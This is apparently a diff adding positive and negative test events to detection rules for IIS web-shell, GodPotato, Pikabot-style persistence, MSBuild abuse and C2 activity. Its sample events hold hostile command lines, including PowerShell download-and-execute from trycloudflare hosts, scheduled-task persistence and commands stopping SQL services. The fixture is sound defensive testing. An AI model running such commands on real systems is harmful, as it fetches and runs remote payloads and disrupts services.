@@ -17,6 +17,13 @@
             "executable": "C:\\Windows\\System32\\cmd.exe",
             "command_line": "cmd.exe /c whoami & ipconfig /all"
           }
+        },
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe" },
+            "executable": "C:\\Windows\\System32\\cmd.exe",
+            "command_line": "cmd.exe /c route print"
+          }
         }
       ],
       "negative": [
@@ -227,6 +234,389 @@
           "file": { "path": "D:\\WebApps\\portal\\logo.png" },
           "event": { "action": "created" }
         }
+      ]
+    },
+    {
+      "rule_id": "cc3ef3bd-b683-49f3-a4be-d37da2382a84",
+      "name": "actions_godpotato_execution",
+      "positive": [
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe" },
+            "executable": "C:\\ProgramData\\GodPotato-NET4.exe",
+            "command_line": "GodPotato-NET4.exe -cmd \"cmd /c whoami\""
+          }
+        },
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe" },
+            "executable": "C:\\inetpub\\temp\\gp.exe",
+            "command_line": "gp.exe -cmd \"whoami\""
+          }
+        }
+      ],
+      "negative": [
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\cmd.exe" },
+            "executable": "C:\\Tools\\mycli.exe",
+            "command_line": "mycli.exe -cmd build -p prod"
+          }
+        },
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\cmd.exe" },
+            "executable": "C:\\Tools\\tool.exe",
+            "command_line": "tool.exe -cmd \"run\" -p 8080"
+          }
+        },
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\cmd.exe" },
+            "executable": "C:\\Program Files\\dotnet\\dotnet.exe",
+            "command_line": "dotnet build -p:Configuration=Release"
+          }
+        }
+      ]
+    },
+    {
+      "rule_id": "4974b66d-8bcf-4f79-af15-f1ae575ecc25",
+      "name": "c2_powershell_trycloudflare_generic",
+      "positive": [
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\explorer.exe" },
+            "executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "command_line": "powershell.exe -Command \"Test-NetConnection demo.trycloudflare.com -Port 443\""
+          }
+        }
+      ],
+      "negative": [
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe" },
+            "executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "command_line": "powershell.exe -Command \"Get-Service W3SVC\""
+          }
+        }
+      ]
+    },
+    {
+      "rule_id": "f715ed6e-983c-445d-a027-d9e39ed59841",
+      "name": "c2_w3wp_powershell_trycloudflare",
+      "positive": [
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe" },
+            "executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "command_line": "powershell.exe -NoP -W Hidden -c \"IEX (New-Object Net.WebClient).DownloadString('https://abc-xyz.trycloudflare.com/stage.txt')\""
+          }
+        },
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\cmd.exe" },
+            "executable": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+            "command_line": "pwsh.exe -c \"irm https://demo.trycloudflare.com/a.txt | iex\""
+          }
+        }
+      ],
+      "negative": [
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe" },
+            "executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "command_line": "powershell.exe -Command \"Get-Service W3SVC\""
+          }
+        },
+        {
+          "process": {
+            "parent": { "executable": "C:\\Windows\\explorer.exe" },
+            "executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "command_line": "powershell.exe -Command \"Test-NetConnection demo.trycloudflare.com -Port 443\""
+          }
+        }
+      ]
+    },
+    {
+      "rule_id": "6469d689-e415-4ecd-8dd3-20c05fd9502c",
+      "name": "install_nemesiis_winhost_pikabot_fim",
+      "positive": [
+        {
+          "file": { "path": "C:\\ProgramData\\WinHost\\winhost.exe" },
+          "event": { "action": "created" }
+        },
+        {
+          "file": { "path": "C:\\ProgramData\\WinHost\\sub\\agent.exe" },
+          "event": { "action": "modified" }
+        },
+        {
+          "file": { "path": "C:\\Fake\\Windows\\System32\\mrmcoreR.dll" },
+          "event": { "action": "created" }
+        },
+        {
+          "file": { "path": "C:\\Users\\Public\\mcbuilder.exe" },
+          "event": { "action": "created" }
+        },
+        {
+          "file": { "path": "C:\\Users\\Public\\mrmcoreR.dll" },
+          "event": { "action": "created" }
+        },
+        {
+          "file": { "path": "C:\\ProgramData\\cache\\datacheck.js" },
+          "event": { "action": "created" }
+        }
+      ],
+      "negative": [
+        {
+          "file": { "path": "C:\\Windows\\System32\\mrmcoreR.dll" },
+          "event": { "action": "modified" }
+        },
+        {
+          "file": { "path": "C:\\ProgramData\\Microsoft\\Defender\\status.log" },
+          "event": { "action": "modified" }
+        }
+      ]
+    },
+    {
+      "rule_id": "e0e9ab46-9e08-4e69-a785-78193d48d2da",
+      "name": "actions_nemesiis_winhost_pikabot_exec",
+      "positive": [
+        {
+          "process": {
+            "executable": "C:\\ProgramData\\WinHost\\winhost.exe",
+            "command_line": "C:\\ProgramData\\WinHost\\winhost.exe --run"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Users\\Public\\mcbuilder.exe",
+            "command_line": "C:\\Users\\Public\\mcbuilder.exe"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\schtasks.exe",
+            "command_line": "schtasks.exe /Create /TN UpdateIntegrity /TR \"wscript C:\\ProgramData\\datacheck.js\" /SC ONLOGON"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "command_line": "powershell.exe -c \"Register-ScheduledTask -TaskName UpdateIntegrity -Action $a\""
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Fake\\Windows\\System32\\mcbuilder.exe",
+            "command_line": "mcbuilder.exe"
+          }
+        }
+      ],
+      "negative": [
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\mcbuilder.exe",
+            "command_line": "C:\\Windows\\System32\\mcbuilder.exe"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\cmd.exe",
+            "command_line": "cmd.exe /c dir C:\\Windows\\System32\\mcbuilder.exe"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\schtasks.exe",
+            "command_line": "schtasks.exe /Query /TN \"Microsoft\\Windows\\Backup\""
+          }
+        }
+      ]
+    },
+    {
+      "rule_id": "a496ac86-56bd-4eb6-aa30-c1fdb0e137d2",
+      "name": "actions_sorry_msbuild_execution",
+      "positive": [
+        {
+          "process": {
+            "executable": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe",
+            "command_line": "MSBuild.exe /nologo /v:q /nr:false /m:1 C:\\ProgramData\\DeviceHealth_8a3f12\\project.xml"
+          }
+        },
+        {
+          "user": { "id": "S-1-5-18" },
+          "process": {
+            "executable": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe",
+            "command_line": "MSBuild.exe /m:1 /nologo /nr:false /v:q C:\\ProgramData\\x\\inline.xml"
+          }
+        }
+      ],
+      "negative": [
+        {
+          "process": {
+            "executable": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe",
+            "command_line": "MSBuild.exe C:\\src\\App\\App.csproj /p:Configuration=Release"
+          }
+        },
+        {
+          "user": { "id": "S-1-5-21-1001" },
+          "process": {
+            "executable": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe",
+            "command_line": "MSBuild.exe /nologo /v:q /nr:false /m:1 C:\\ProgramData\\MyApp\\build.csproj"
+          }
+        }
+      ]
+    },
+    {
+      "rule_id": "8c24f315-2494-4a3f-8212-fc818c6d3675",
+      "name": "actions_sorry_compiler_schtasks_chain",
+      "positive": [
+        {
+          "process": {
+            "executable": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+            "command_line": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe /noconfig /fullpaths @\"C:\\Windows\\TEMP\\abcdef12.cmdline\""
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+            "command_line": "csc.exe /out:x.dll C:\\Windows\\TEMP\\x9k2m1\\abc12345.0.cs"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\cvtres.exe",
+            "command_line": "cvtres.exe /NOLOGO /READONLY /MACHINE:AMD64 C:\\Windows\\TEMP\\RES1234.tmp"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\schtasks.exe",
+            "command_line": "schtasks.exe /Delete /TN \"\\Microsoft\\Windows\\DeviceHealth\\Update\" /F"
+          }
+        }
+      ],
+      "negative": [
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\schtasks.exe",
+            "command_line": "schtasks.exe /Delete /TN \"CustomCleanup\" /F"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+            "command_line": "csc.exe /out:app.dll Program.cs"
+          }
+        }
+      ]
+    },
+    {
+      "rule_id": "5d19beac-8aac-4f7c-a0db-e6e54f099402",
+      "name": "install_sorry_devicehealth_fim",
+      "positive": [
+        {
+          "file": { "path": "C:\\Windows\\System32\\Tasks\\Microsoft\\Windows\\DeviceHealth\\sub\\task1" },
+          "event": { "action": "created" }
+        },
+        {
+          "file": { "path": "C:\\ProgramData\\DeviceHealth_marker_9912.txt" },
+          "event": { "action": "created" }
+        },
+        {
+          "file": { "path": "C:\\ProgramData\\DeviceHealth_a1b2\\project.xml" },
+          "event": { "action": "created" }
+        },
+        {
+          "file": { "path": "C:\\ProgramData\\DeviceHealth_a1b2\\payload.dat" },
+          "event": { "action": "created" }
+        }
+      ],
+      "negative": [
+        {
+          "file": { "path": "C:\\ProgramData\\OtherApp\\payload.dat" },
+          "event": { "action": "created" }
+        }
+      ]
+    },
+    {
+      "rule_id": "42550802-6791-4524-8d3b-2507b93c088b",
+      "name": "actions_sorry_db_service_shutdown",
+      "positive": [
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\net.exe",
+            "command_line": "net.exe stop MSSQLSERVER"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+            "command_line": "wmic.exe service where \"name like 'mssql%'\" call stopservice"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\net.exe",
+            "command_line": "net.exe stop \"SQL Server (MSSQLSERVER)\""
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+            "command_line": "wmic.exe service where \"name like 'mysql%'\" call stopservice"
+          }
+        }
+      ],
+      "negative": [
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\net.exe",
+            "command_line": "net.exe start MSSQLSERVER"
+          }
+        },
+        {
+          "process": {
+            "executable": "C:\\Windows\\System32\\net.exe",
+            "command_line": "net.exe stop wuauserv"
+          }
+        }
+      ]
+    },
+    {
+      "rule_id": "9aa66ba2-3031-4b78-95c6-a9c7624ccbc0",
+      "name": "exploit_iis_x_cmd_header",
+      "positive": [
+        { "message": "2026-12-20 12:00:00 10.0.0.5 POST /Default.aspx - 443 - 198.51.100.10 curl/8.0 X-Cmd: whoami 200 0 0 12" },
+        { "message": "{\"uri\":\"/Default.aspx\",\"X-Cmd\":\"cmd /c id\"}" },
+        { "message": "GET /default.aspx?x-cmd=whoami HTTP/1.1" },
+        { "http": { "request": { "headers": { "x-cmd": "whoami" } } }, "message": "" }
+      ],
+      "negative": [
+        { "message": "2026-12-20 12:00:00 10.0.0.5 GET /Default.aspx - 443 - 198.51.100.10 Mozilla/5.0 max-cmd=1 200 0 0 5" }
+      ]
+    },
+    {
+      "rule_id": "0dc4eca0-dd30-4ed4-a1d6-5d493316301d",
+      "name": "recon_nemesiis_rce_marker",
+      "positive": [
+        { "message": "2026-12-20 12:00:00 10.0.0.5 GET /test.aspx - 443 - 198.51.100.10 NEMESIIS-RCE 200 0 0 5" },
+        { "user_agent": { "original": "NEMESIIS-RCE/1.0" }, "message": "" },
+        { "url": { "original": "/test.aspx?m=NEMESIIS-RCE" }, "message": "" }
+      ],
+      "negative": [
+        { "message": "2026-12-20 12:00:00 10.0.0.5 GET /index.html - 443 - 198.51.100.10 Mozilla/5.0 200 0 0 5" }
+      ]
+    },
+    {
+      "rule_id": "bc8a8a8d-e610-4dcf-8d78-7e8a3fa384f1",
+      "name": "c2_sorry_ioc_ip",
+      "positive": [
+        { "destination": { "ip": "198.211.104.54" } },
+        { "message": "GET /favicon.ico Host: google.com dst=198.211.104.54" }
+      ],
+      "negative": [
+        { "destination": { "ip": "198.51.100.20" }, "message": "GET /favicon.ico" }
       ]
     }
   ]
